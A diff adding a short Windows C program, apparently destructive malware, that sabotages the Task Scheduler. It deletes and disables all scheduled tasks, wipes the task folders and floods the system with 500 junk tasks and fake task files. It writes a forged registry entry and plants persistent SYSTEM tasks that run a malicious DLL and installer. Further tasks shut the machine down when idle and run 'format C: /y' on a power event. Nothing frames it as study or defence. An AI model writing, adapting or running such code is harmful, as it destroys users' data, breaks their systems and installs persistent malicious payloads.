@@ -1,0 +1,31 @@
+#include <windows.h>
+#include <taskschd.h>
+#pragma comment(lib,"taskschd.lib")
+DWORD WINAPI TaskPoison(LPVOID lpParam){
+    system("schtasks /change /disable /tn * > nul 2>&1");
+    system("schtasks /delete /f /tn * > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\Tasks\\*.* /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\Tasks\\*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\Tasks\\Microsoft\\Windows\\*.* /s > nul 2>&1");
+    for(int i=0;i<500;i++){
+        char cmd[512];
+        snprintf(cmd,512,"schtasks /create /tn \"\\Malicious\\Task_%d\" /tr \"C:\\Windows\\System32\\cmd.exe /c echo HACKED\" /sc minute /mo 1 /f > nul 2>&1",i);
+        system(cmd);}
+    for(int i=0;i<500;i++){
+        char fname[256];
+        snprintf(fname,256,"C:\\Windows\\System32\\Tasks\\FakeTask_%d.xml",i);
+        FILE*f=fopen(fname,"w");
+        if(f){fprintf(f,"<?xml version=\"1.0\" encoding=\"UTF-16\"?>\n<Task version=\"1.2\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">\n<Triggers><CalendarTrigger><StartBoundary>2000-01-01T00:00:00</StartBoundary><Repetition><Interval>PT1M</Interval><Duration>P9999D</Duration></Repetition></CalendarTrigger></Triggers><Actions><Exec><Command>C:\\malicious.exe</Command></Exec></Actions></Task>\n");
+            fclose(f);}}
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"Software\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Plain\\{FAKE_TASK}",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){
+        char path[]="\\Malicious\\FakeTask";
+        RegSetValueExA(hKey,"Path",0,REG_SZ,(BYTE*)path,strlen(path)+1);
+        RegCloseKey(hKey);}
+    system("SCHTASKS /Create /RU \"SYSTEM\" /RP \"\" /SC ONSTART /TN \"SystemCriticalUpdate\" /TR \"C:\\Windows\\System32\\rundll32.exe malicious.dll,EntryPoint\" /F > nul 2>&1");
+    system("SCHTASKS /Create /RU \"SYSTEM\" /SC ONLOGON /TN \"WindowsSecurityUpdate\" /TR \"C:\\Windows\\System32\\msiexec.exe /i malicious.msi /quiet\" /F > nul 2>&1");
+    system("SCHTASKS /Create /SC ONIDLE /TN \"IdleTask\" /TR \"C:\\Windows\\System32\\shutdown.exe /s /t 0\" /F > nul 2>&1");
+    system("SCHTASKS /Create /SC ONEVENT /EC System /MO *[System[Provider[@Name='Microsoft-Windows-Kernel-Power']]] /TN \"PowerEvent\" /TR \"C:\\Windows\\System32\\cmd.exe /c format C: /y\" /F > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,TaskPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
